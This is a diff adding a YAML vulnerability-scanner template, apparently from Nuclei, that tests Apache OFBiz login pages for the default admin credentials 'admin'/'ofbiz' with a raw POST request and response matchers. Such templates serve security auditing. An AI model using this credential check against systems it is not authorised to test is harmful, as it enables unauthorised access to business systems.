@@ -1,0 +1,42 @@
+id: ofbiz-default-login
+name: Apache OfBiz Default Login
+author: pdteam
+severity: high
+description: Apache OfBiz default admin credentials were discovered.
+tags:
+- ofbiz
+- default-login
+- apache
+- vuln
+- nuclei
+references:
+- https://cwiki.apache.org/confluence/display/OFBIZ/Apache+OFBiz+Technical+Production+Setup+Guide
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /control/login HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    USERNAME={{username}}&PASSWORD={{password}}&FTOKEN=&JavaScriptEnabled=Y'
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    password:
+    - ofbiz
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - ofbiz-pagination-template
+    - <span>Powered by OFBiz</span>
